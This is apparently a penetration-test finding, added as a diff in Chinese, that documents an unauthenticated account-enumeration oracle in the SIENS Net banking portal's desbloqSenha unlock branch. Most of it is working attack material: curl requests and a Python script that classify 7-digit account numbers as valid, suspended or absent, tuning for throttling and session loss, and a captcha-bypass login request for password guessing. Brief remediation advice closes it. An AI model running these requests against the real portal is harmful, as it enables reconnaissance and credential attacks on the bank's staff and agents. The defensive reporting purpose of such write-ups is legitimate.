@@ -1,0 +1,102 @@
+# SIENS Net 门户 /programas/0000.php desbloqSenha 未授权账号枚举 oracle
+# 组件：SIENS Net 银行门户（PHP 前端 + COBOL 后端 ROT0001）
+# 入口：https://<HOST>/programas/0000.php （txt_var=desbloqSenha，"Solicitar Desbloqueio de Acesso"）
+# 性质：零凭据（仅需首页半匿名会话）即可枚举 7 位账号的存在性 / 在职 / 停用状态
+
+## 0. 前置 / 环境
+- 目标 SIENS Net 门户可达；本机若走 HTTP 代理，curl 必须加 --noproxy '*'，
+  否则代理页会返回假 200 / 假 403（本类目标的第一误报源）。
+- 无需任何账号、口令、验证码。
+
+## 1. 成对取半匿名会话（Cookie 与 sessao 必须同一次 GET）
+#    响应 200 / 约 34000B；Set-Cookie 的 <名字>=<值> 与正文 var sessao 同名同值
+curl -sk --noproxy '*' -c ck.txt "https://<HOST>/index.php" -o index.html
+grep -o 'var sessao = "[^"]*"' index.html
+# -> var sessao = "<SID>"      （SID 即下面 txt 的 sessao 参数值）
+
+## 2. 单点判定请求（form-urlencoded）
+##    判据只看返回页里 div_sMensagem.innerHTML 的文案；均 HTTP 200 / 约 116B
+curl -sk --noproxy '*' -b ck.txt -X POST "https://<HOST>/programas/0000.php" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "sessao=<SID>&txt_codemp=01&txt_usuario=<7位候补>&txt_acesso=00000001&txt_var=desbloqSenha&txt_cpfcnpj=00000000000&txt_nome=TESTE&txt_email=t@t.com&form=form"
+
+# 字段说明：
+#   sessao        首页内联 var sessao（与 Cookie 同源）
+#   txt_codemp    企业号，固定 01（银行自身）
+#   txt_usuario   7 位账号（源系统账号号；首位数字即账号类型）
+#   txt_acesso    8 位访问码，此处占位 00000001（oracle 不校验它）
+#   txt_var       固定 desbloqSenha（走"申请解锁"分支，绕过口令）
+#   txt_cpfcnpj   CPF/CNPJ，占位 13 位 0；有效账号会卡在这一步的校验位
+#   txt_nome / txt_email / form   必填占位，缺任一字段会回落首页表单
+
+## 3. 五态判据（实测文案 → 语义）
+#  「CNPJ/CPF (00000000000000) Incorreto.」
+#       -> 该 7 位号有效且在职（已通过 ROT0001 账号校验，仅差合法 CPF 校验位）
+#         例：1000003（在职 vendedor）；0000001/0000003/0000004/0000010/0000100（员工号）
+#  「Acesso com vendedor (000001) desligado ou suspenso.」
+#       -> 号段存在、该售货员停用/离职        例：1000001
+#  「Acesso (00000001) com Cobrador (000000) não cadastrado.(23)」
+#       -> 号段存在、收款员未建档            例：2000000
+#  「Usuário (NNNNNNN) não cadastrado.」
+#       -> 该号不存在                        例：5000000
+#  「Usuário (NNNNNNN) suspenso.」
+#       -> 该号存在但被停用                  例：0000002
+
+## 4. 号段语义（首位数字 = 账号类型，先圈定范围再逐号打）
+#   0xxxxxx  员工 / 系统号
+#   1xxxxxx  售货员 vendedor
+#   2xxxxxx  收款员 cobrador
+#   3 / 5 / 9 开头   整段不存在 -> 直接判 none，不逐号浪费配额
+
+## 5. 批量枚举骨架（python3，单线程 + 限速）
+#    注意：requests 需 trust_env=False；成对取 Cookie/sessao 后复用一次会话
+import re, time, requests
+S = requests.Session(); S.trust_env = False
+HOST = "https://<HOST>"
+r = S.get(HOST + "/index.php", verify=False, timeout=20)
+sid = re.search(r'var\s+sessao\s*=\s*"([^"]+)"', r.text).group(1)
+
+def probe(u):
+    body = {"sessao": sid, "txt_codemp": "01", "txt_usuario": u,
+            "txt_acesso": "00000001", "txt_var": "desbloqSenha",
+            "txt_cpfcnpj": "00000000000", "txt_nome": "TESTE",
+            "txt_email": "t@t.com", "form": "form"}
+    t = S.post(HOST + "/programas/0000.php", data=body, verify=False, timeout=20).text
+    if "Incorreto." in t:                      return "VALID_IN_SERVICE"
+    if "desligado ou suspenso" in t:           return "SUSPENDED_VENDOR"
+    if "não cadastrado.(23)" in t:             return "COBRADOR_NAO_CAD"
+    if "suspenso." in t:                       return "SUSPENDED_USER"
+    if "não cadastrado." in t:                 return "NOT_EXIST"
+    return "OTHER"                              # 出现 OTHER 需先怀疑代理假页/会话失效
+
+for i in range(1, 100):
+    u = "1%06d" % i
+    print(u, probe(u)); time.sleep(1.0)
+
+## 6. 稳定性/证伪条件
+#  - 同一输入重复 3 次应字节级一致；实测 108 随机样本分布
+#    NOT_EXIST 81 / COBRADOR_NAO_CAD 20 / VALID 6 / SUSPENDED 1，零 OTHER 零抖动。
+#  - 若不同号多返回同一固定文案，或重复抖动 -> oracle 不成立（先查会话/代理）。
+
+## 6-bis. 限速、并发与断点续跑（finding #1251 实际利用复测，2026-11-13 17:43-17:55）
+#  吞吐实测：串行单请求 1.8 / 2.03 / 2.16 / 3.21 s —— 节流在目标侧，不是本地网络；
+#            单线程理论上限约 1800 号/小时，全空间（百万级）在单任务内不可完成。
+#  并发：8 路并发打 32 个号 -> **全部**返回约 116B 的会话失效壳
+#            document.getElementById(...) 前段的 'window.location = "h…'
+#        -> 同一 sessao 并发 = 自废会话：必须串行，且遇壳即重建会话，绝不把壳记成 absent。
+#  会话寿命：约每 800 次请求重建一次（重新 GET /index.php，Cookie 与 sessao 同时换新）。
+#  产出样例：0xxxxxx 段 0000001-0000100 共 51 个有应答样本
+#            valid_active 40 / suspended 11 / absent 0
+#        —— 员工号段 absent 恒 0 属正常（该段密集分配），不能据此判 oracle 失效。
+#  结论定位：定点判定（2-3 个号）分钟级可完成；范围抽样（百级）十几分钟；
+#            全空间枚举不现实，写报告按"受限利用"表述，勿夸大为可脱库。
+
+## 6-ter. 旁证：登录端可省略验证码
+#  POST /index.php  action=validate_captcha&txt_tipo_login=1&txt_codusr=<号>&txt_senha=<猜测>
+#  -> 200 / 约 18566B，回「incorreta.」；验证码字段缺失也被接受。
+#  说明口令校验同样无验证码门槛（但该轮未爆破出任何有效口令，仅记录面）。
+
+## 7. 修复建议（给防守方）
+#  - 0000.php 的 desbloqSenha 分支必须先校验登录态或做 CAPTCHA/频控；
+#  - 后端 ROT0001 不应在未认证阶段区分「不存在 / 停用 / 在职」，统一返回同一文案；
+#  - 登录端 validate_captcha 必须真正强制校验验证码。
